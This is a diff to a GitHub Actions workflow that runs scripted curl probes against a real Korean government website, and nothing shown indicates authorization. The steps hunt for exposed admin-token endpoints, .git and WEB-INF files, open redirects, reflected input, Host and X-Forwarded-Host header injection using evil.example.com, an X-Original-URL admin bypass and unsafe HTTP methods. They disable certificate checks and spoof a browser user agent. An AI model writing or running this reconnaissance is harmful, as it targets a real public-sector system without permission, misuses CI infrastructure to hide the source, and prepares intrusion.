@@ -6,26 +6,21 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-      - name: routes
+      - name: p1
         run: |
           set +e
           UA="Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
-          probe(){ local n=$1 u=$2 c rc; c=$(curl -sSL --max-redirs 3 -m 25 -A "$UA" -k -o "/tmp/$n.out" -w '%{http_code} %{size_download} %{content_type} url=%{url_effective}' "$u" 2>/tmp/$n.err); rc=$?; printf "%-14s %s rc=%s %s\n" "$n" "$c" "$rc" "$(head -c 70 /tmp/$n.err|tr '\n' ' ')"; }
-          probe ROBOTS https://www.kics.go.kr/robots.txt
-          probe ADMINTOKEN https://www.kics.go.kr/pub-api/admin-token
-          probe TOKENVERIFY https://www.kics.go.kr/pub-api/token-verify/PROBE123
-          probe UIENV https://www.kics.go.kr/pub-api/UiEnviromentsInfo
-          probe SRVTIME "https://www.kics.go.kr/websquare/serverTime.wq?pattern=yyyyMMddHHmmssSSS"
-          probe TKINIT "https://www.kics.go.kr/transkeyServlet?op=getInitTime"
-          probe TKTOKEN "https://www.kics.go.kr/transkeyServlet?op=getToken"
-          probe GITHEAD https://www.kics.go.kr/.git/HEAD
-          probe WEBINF https://www.kics.go.kr/WEB-INF/web.xml
-          probe USERINFO https://www.kics.go.kr/api/pp/mbr/mbra/ppaa010/checkUserInfo
-          probe MENUITEM "https://www.kics.go.kr/portal/site/public2012/menuitem.8edb4a3446374da7119c3981ec2007a0?ReturnURL=//example.com"
-          probe DEBUGMODE "https://www.kics.go.kr/3k4B?debugMode=true"
-          probe PORTAL "https://www.kics.go.kr/portal/"
-          probe ADCHK https://www.kics.go.kr/adchk
-          probe INSPO3K4B https://inscpo.kr/3k4B
-          echo "--- hdr ---"; curl -sS -m 25 -A "$UA" -k -D - -o /dev/null https://www.kics.go.kr/
-          echo "--- ROOT ---"; head -c 700 /tmp/ROOT.out
-          echo; echo "--- done ---"
+          B="https://www.kics.go.kr"
+          echo "### BODIES"
+          for p in "/pub-api/admin-token" "/pub-api/token-verify/PROBE123" "/pub-api/token-verify/" "/websquare/serverTime.wq?pattern=yyyyMMddHHmmssSSS" "/transkeyServlet?op=getInitTime" "/transkeyServlet?op=getToken" "/transkeyServlet?op=getKeyboardHash" "/portal/site/public2012/menuitem.8edb4a3446374da7119c3981ec2007a0?ReturnURL=//example.com" "/robots.txt" "/adchk"; do
+            echo "--- GET $p"; curl -sSL -m 25 -A "$UA" -k -w '\n[code=%{http_code} size=%{size_download}]\n' "$B$p" | head -c 700; echo
+          done
+          echo "### 3k4B reflection probes"
+          echo "--- 3k4B?Keyword=PROBE12345"; curl -sS -m 25 -A "$UA" -k -w '\n[%{http_code} %{size_download}]\n' "$B/3k4B?page=1&BoardID=1&Keyword=PROBE12345&cd=1&url=http://example.com&returnUrl=.." -o /tmp/a.out; grep -c "PROBE12345" /tmp/a.out
+          echo "--- HDR X-Forwarded-Host/X-Original-URL"; curl -sS -m 25 -A "$UA" -k -H "X-Forwarded-Host: evil.example.com" -H "X-Original-URL: /admin" -w '\n[%{http_code} %{size_download}]\n' -o /tmp/b.out "$B/"; grep -c "evil.example.com" /tmp/b.out
+          echo "--- OPTIONS /3k4B"; curl -sS -m 25 -A "$UA" -k -X OPTIONS -D - -o /dev/null "$B/3k4B" | head -12
+          echo "--- TRACE /"; curl -sS -m 25 -A "$UA" -k -X TRACE -w '\n[%{http_code}]\n' "$B/" | head -6
+          echo "--- PUT /3k4B"; curl -sS -m 25 -A "$UA" -k -X PUT -w '\n[%{http_code}]\n' -o /dev/null "$B/3k4B"
+          echo "--- Host override"; curl -sS -m 25 -A "$UA" -k -H "Host: www.kics.go.kr" -w '\n[%{http_code}]\n' -o /dev/null "https://116.67.124.65/"
+          echo "### headers /3k4B and /"; for p in "/3k4B" "/" "/adchk"; do echo "--- $p"; curl -sS -m 25 -A "$UA" -k -D - -o /dev/null "$B$p" | head -25; done
+          echo "### done"
